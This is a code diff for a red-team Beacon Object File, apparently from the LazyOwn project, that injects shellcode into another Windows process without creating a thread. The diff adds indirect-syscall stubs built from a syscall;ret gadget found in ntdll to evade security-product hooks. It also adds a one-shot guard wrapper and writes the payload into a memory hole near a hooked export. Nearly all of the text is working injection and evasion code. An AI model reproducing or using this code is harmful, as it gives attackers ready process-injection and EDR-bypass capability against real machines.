@@ -1,35 +1,14 @@
 /*
-	This file is part of Black Basalt Beacon.
-
-	Black Basalt Beacon Object file prot is not free software: 
-	you can't redistribute it and/or modify
-	it under the terms of our private License as published by
-	the LazyOwn RedTeam, either version 1 of the License, or
-	(at your option) any later version.
-
-	Black Basalt Beacon BOF LazyLoader is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	License for more details.
-
-	You should have received a copy of the icense
-	along with Black Basalt Beacon BOF LazyLoader.  If not, see <https://lazyown.ct.ws/>.
-
-	Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
-	x86_64-w64-mingw32-gcc -c \
-	  -fno-stack-protector \
-	  -fno-asynchronous-unwind-tables \
-	  -s \
-	  -O2 \
-	  -masm=intel \
-	  -nostdlib \
-	  -fno-ident \
-	  -fno-exceptions \
-	  -fno-unwind-tables \
-	  shellcodeloader.c -o shellcodeloader.x64.o && cp shellcodeloader.x64.o /home/grisun0/LazyOwn/sessions
-
-
-*/
+ * This file is part of Black Basalt Beacon / LazyOwn.
+ * SPDX-License-Identifier: LicenseRef-AGPL-NOAI-1.0
+ *
+ * Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
+ *
+ * Licensed under the AGPLv3 plus the NOAI terms of the
+ * AGPLv3 + NO ANTHROPIC + NO OPENAI + NO GOOGLE + NO XAI
+ * License (AGPL-NOAI-1.0). See the LICENSE file in this
+ * repository for the complete terms.
+ */
 #define WIN32_LEAN_AND_MEAN
 #include <windows.h>
 #include "beacon.h"
@@ -387,15 +366,59 @@ cleanup_dll:
 }
 
 // ================================
+// SYSCALLS INDIRECTOS
+// ================================
+static BYTE* find_syscall_gadget(HMODULE mod) {
+    if (!mod) return NULL;
+    BYTE* base = (BYTE*)mod;
+    IMAGE_DOS_HEADER* dos = (IMAGE_DOS_HEADER*)base;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) return NULL;
+    IMAGE_NT_HEADERS* nt = (IMAGE_NT_HEADERS*)(base + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE) return NULL;
+    IMAGE_SECTION_HEADER* sec = (IMAGE_SECTION_HEADER*)((BYTE*)&nt->OptionalHeader + nt->FileHeader.SizeOfOptionalHeader);
+    for (int i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+        if (!(sec[i].Characteristics & IMAGE_SCN_MEM_EXECUTE)) continue;
+        BYTE* p = base + sec[i].VirtualAddress;
+        DWORD sz = sec[i].Misc.VirtualSize ? sec[i].Misc.VirtualSize : sec[i].SizeOfRawData;
+        for (DWORD j = 0; j + 3 <= sz; j++) {
+            if (p[j] == 0x0F && p[j+1] == 0x05 && p[j+2] == 0xC3)
+                return p + j;
+        }
+    }
+    return NULL;
+}
+
+static DWORD get_ssn(BYTE* fn) {
+    if (!fn) return 0;
+    if (fn[0] == 0x4C && fn[1] == 0x8B && fn[2] == 0xD1 && fn[3] == 0xB8)
+        return *(DWORD*)(fn + 4);
+    for (int i = 0; i < 24; i++) {
+        if (fn[i] == 0xB8) return *(DWORD*)(fn + i + 1);
+    }
+    return 0;
+}
+
+static void* build_indirect_stub(BYTE* buf, DWORD ssn, void* gadget) {
+    BYTE* p = buf;
+    // mov r10, rcx
+    *p++ = 0x4C; *p++ = 0x8B; *p++ = 0xD1;
+    // mov eax, ssn
+    *p++ = 0xB8; my_memcpy(p, &ssn, 4); p += 4;
+    // mov r11, gadget (must not clobber eax = ssn)
+    *p++ = 0x49; *p++ = 0xBB; my_memcpy(p, &gadget, 8); p += 8;
+    // jmp r11
+    *p++ = 0x41; *p++ = 0xFF; *p++ = 0xE3;
+    return buf;
+}
+
+// ================================
 // BÚSQUEDA DE MEMORY HOLE
 // ================================
-UINT_PTR findMemoryHole(HANDLE proc, UINT_PTR exportAddr, SIZE_T size) {
+UINT_PTR findMemoryHole(HANDLE proc, UINT_PTR exportAddr, SIZE_T size, void* ntAlloc) {
     UINT_PTR remoteLdrAddr;
     BOOL foundMem = FALSE;
     NTSTATUS status;
-
-    HMODULE ntdllBase = _GetModuleHandle(0x467f5122); // Hash de "ntdll.dll"
-    typeNtAllocateVirtualMemory pNtAllocateVirtualMemory = (typeNtAllocateVirtualMemory)_GetProcAddress(ntdllBase, 0xf7eb76b1);
+    typeNtAllocateVirtualMemory pNtAllocateVirtualMemory = (typeNtAllocateVirtualMemory)ntAlloc;
 
     if (!pNtAllocateVirtualMemory) return 0;
 
@@ -489,18 +512,48 @@ void go(char *args, int alen) {
 
     // Get base address of ntdll, used for ntapi calls.
     HMODULE ntdllBase = _GetModuleHandle(0x467f5122); // HashStringNtdll
+    if (!ntdllBase) {
+        BeaconPrintf(CALLBACK_ERROR, "[THREADLESS] No se encontro ntdll.dll\n");
+        goto cleanup;
+    }
 
-    // Parse required NTAPI functions
-    typeNtOpenProcess pNtOpenProcess = (typeNtOpenProcess)_GetProcAddress(ntdllBase, 0xc9465091); // HashStringNtOpenProcess
-    typeNtAllocateVirtualMemory pNtAllocateVirtualMemory = (typeNtAllocateVirtualMemory)_GetProcAddress(ntdllBase, 0xf7eb76b1); // HashStringNtAllocateVirtualMemory
-    typeNtProtectVirtualMemory pNtProtectVirtualMemory = (typeNtProtectVirtualMemory)_GetProcAddress(ntdllBase, 0xae75b471); // HashStringNtProtectVirtualMemory
-    typeNtWriteVirtualMemory pNtWriteVirtualMemory = (typeNtWriteVirtualMemory)_GetProcAddress(ntdllBase, 0x8513601); // HashStringNtWriteVirtualMemory
-    typeNtClose pNtClose = (typeNtClose)_GetProcAddress(ntdllBase, 0xa3ec3880); // HashStringNtClose
+    BYTE* pOpenProcess = (BYTE*)_GetProcAddress(ntdllBase, 0xc9465091); // NtOpenProcess
+    BYTE* pAllocateVM  = (BYTE*)_GetProcAddress(ntdllBase, 0xf7eb76b1); // NtAllocateVirtualMemory
+    BYTE* pProtectVM   = (BYTE*)_GetProcAddress(ntdllBase, 0xae75b471); // NtProtectVirtualMemory
+    BYTE* pWriteVM     = (BYTE*)_GetProcAddress(ntdllBase, 0x8513601);  // NtWriteVirtualMemory
+    BYTE* pClose       = (BYTE*)_GetProcAddress(ntdllBase, 0xa3ec3880); // NtClose
 
-    if (pNtOpenProcess == 0 || pNtAllocateVirtualMemory == 0 || pNtProtectVirtualMemory == 0 || pNtWriteVirtualMemory == 0 || pNtClose == 0) {
+    if (!pOpenProcess || !pAllocateVM || !pProtectVM || !pWriteVM || !pClose) {
         BeaconPrintf(CALLBACK_ERROR, "[THREADLESS] Unable to locate NTAPI functions from ntdll.dll");
         goto cleanup;
     }
+
+    BYTE* gadget = find_syscall_gadget(ntdllBase);
+    if (!gadget) {
+        BeaconPrintf(CALLBACK_ERROR, "[THREADLESS] No se encontro gadget syscall;ret en ntdll\n");
+        goto cleanup;
+    }
+
+    DWORD ssnOpen = get_ssn(pOpenProcess);
+    DWORD ssnAlloc = get_ssn(pAllocateVM);
+    DWORD ssnProtect = get_ssn(pProtectVM);
+    DWORD ssnWrite = get_ssn(pWriteVM);
+    DWORD ssnClose = get_ssn(pClose);
+    if (!ssnOpen || !ssnAlloc || !ssnProtect || !ssnWrite || !ssnClose) {
+        BeaconPrintf(CALLBACK_ERROR, "[THREADLESS] No se pudieron leer los SSN de ntdll\n");
+        goto cleanup;
+    }
+
+    BYTE* stubs = (BYTE*)pVirtualAlloc_fn(NULL, 0x200, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (!stubs) {
+        BeaconPrintf(CALLBACK_ERROR, "[THREADLESS] VirtualAlloc para stubs fallo\n");
+        goto cleanup;
+    }
+    typeNtOpenProcess pNtOpenProcess = (typeNtOpenProcess)build_indirect_stub(stubs + 0*32, ssnOpen, gadget);
+    typeNtAllocateVirtualMemory pNtAllocateVirtualMemory = (typeNtAllocateVirtualMemory)build_indirect_stub(stubs + 1*32, ssnAlloc, gadget);
+    typeNtProtectVirtualMemory pNtProtectVirtualMemory = (typeNtProtectVirtualMemory)build_indirect_stub(stubs + 2*32, ssnProtect, gadget);
+    typeNtWriteVirtualMemory pNtWriteVirtualMemory = (typeNtWriteVirtualMemory)build_indirect_stub(stubs + 3*32, ssnWrite, gadget);
+    typeNtClose pNtClose = (typeNtClose)build_indirect_stub(stubs + 4*32, ssnClose, gadget);
 
     // Get handle to target process
     HANDLE pHandle = NULL;
@@ -517,7 +570,7 @@ void go(char *args, int alen) {
     }
 
     // Locate memory hole for shellcode to reside in.
-    UINT_PTR loaderAddress = findMemoryHole(pHandle, exportAddress, sizeof(char) * 64 + shellcodeData.len);
+    UINT_PTR loaderAddress = findMemoryHole(pHandle, exportAddress, 128 + shellcodeData.len, pNtAllocateVirtualMemory);
     if (loaderAddress == 0) {
         BeaconPrintf(CALLBACK_ERROR, "[THREADLESS] Unable to locate memory hole within 2G of export address");
         goto CLEANUP;
@@ -541,6 +594,21 @@ void go(char *args, int alen) {
     for (int i = 0; i < 8; i++) {
         shellcodeLoader[18 + i] = ((char*)&originalBytes)[i];
     }
+
+    // One-shot guard wrapper (runs once even if several threads hit the hook)
+    UINT_PTR payloadAddr = loaderAddress + sizeof(shellcodeLoader) + 26;
+    UINT_PTR flagAddr = (payloadAddr + shellcodeData.len + 7) & ~(UINT_PTR)7;
+    UINT_PTR zero = 0;
+    unsigned char wrapper[26];
+    int wi = 0;
+    wrapper[wi++] = 0x49; wrapper[wi++] = 0xBB; // mov r11, flagAddr
+    my_memcpy(&wrapper[wi], &flagAddr, 8); wi += 8;
+    wrapper[wi++] = 0x48; wrapper[wi++] = 0xC7; wrapper[wi++] = 0xC1; // mov rcx, 1
+    wrapper[wi++] = 0x01; wrapper[wi++] = 0; wrapper[wi++] = 0; wrapper[wi++] = 0;
+    wrapper[wi++] = 0x49; wrapper[wi++] = 0x87; wrapper[wi++] = 0x0B; // xchg [r11], rcx
+    wrapper[wi++] = 0x48; wrapper[wi++] = 0x85; wrapper[wi++] = 0xC9; // test rcx, rcx
+    wrapper[wi++] = 0x74; wrapper[wi++] = 0x01;                       // je +1
+    wrapper[wi++] = 0xC3;                                             // ret
 
     // Change exportAddress memory to rwx
     SIZE_T regionSize = 8;
@@ -567,8 +635,8 @@ void go(char *args, int alen) {
         goto CLEANUP;
     }
 
-    // Write payload
-    regionSize = sizeof(shellcodeLoader) + shellcodeData.len;
+    // Write payload region: stub + guard wrapper + payload + flag
+    regionSize = 128 + shellcodeData.len;
     status = pNtProtectVirtualMemory(pHandle, (PVOID*)&loaderAddress, &regionSize, PAGE_READWRITE, &oldProtect);
     if (!NT_SUCCESS(status)) {
         BeaconPrintf(CALLBACK_ERROR, "[THREADLESS] Unable to change page protections @ 0x%llx, status: 0x%lx", loaderAddress, status);
@@ -581,13 +649,23 @@ void go(char *args, int alen) {
         goto CLEANUP;
     }
 
-    status = pNtWriteVirtualMemory(pHandle, (PVOID)(loaderAddress + sizeof(shellcodeLoader)), (PVOID)shellcodeData.data, (ULONG)shellcodeData.len, &bytesWritten);
-    if (!NT_SUCCESS(status) || bytesWritten != shellcodeData.len) {
-        BeaconPrintf(CALLBACK_ERROR, "[THREADLESS] Unable to write payload @ 0x%llx, status: 0x%lx", loaderAddress + sizeof(shellcodeLoader), status);
+    UINT_PTR wrapperAddr = loaderAddress + sizeof(shellcodeLoader);
+    status = pNtWriteVirtualMemory(pHandle, (PVOID)wrapperAddr, (PVOID)wrapper, sizeof(wrapper), &bytesWritten);
+    if (!NT_SUCCESS(status) || bytesWritten != sizeof(wrapper)) {
+        BeaconPrintf(CALLBACK_ERROR, "[THREADLESS] Unable to write guard wrapper @ 0x%llx, status: 0x%lx", wrapperAddr, status);
         goto CLEANUP;
     }
 
+    status = pNtWriteVirtualMemory(pHandle, (PVOID)payloadAddr, (PVOID)shellcodeData.data, (ULONG)shellcodeData.len, &bytesWritten);
+    if (!NT_SUCCESS(status) || bytesWritten != shellcodeData.len) {
+        BeaconPrintf(CALLBACK_ERROR, "[THREADLESS] Unable to write payload @ 0x%llx, status: 0x%lx", payloadAddr, status);
+        goto CLEANUP;
+    }
+
+    status = pNtWriteVirtualMemory(pHandle, (PVOID)flagAddr, (PVOID)&zero, sizeof(zero), &bytesWritten);
+
     // Restore original protections
+    regionSize = 128 + shellcodeData.len;
     status = pNtProtectVirtualMemory(pHandle, (PVOID*)&loaderAddress, &regionSize, oldProtect, &oldProtect);
     if (!NT_SUCCESS(status)) {
         BeaconPrintf(CALLBACK_ERROR, "[THREADLESS] Unable to restore page protections @ 0x%llx, status: 0x%lx", loaderAddress, status);
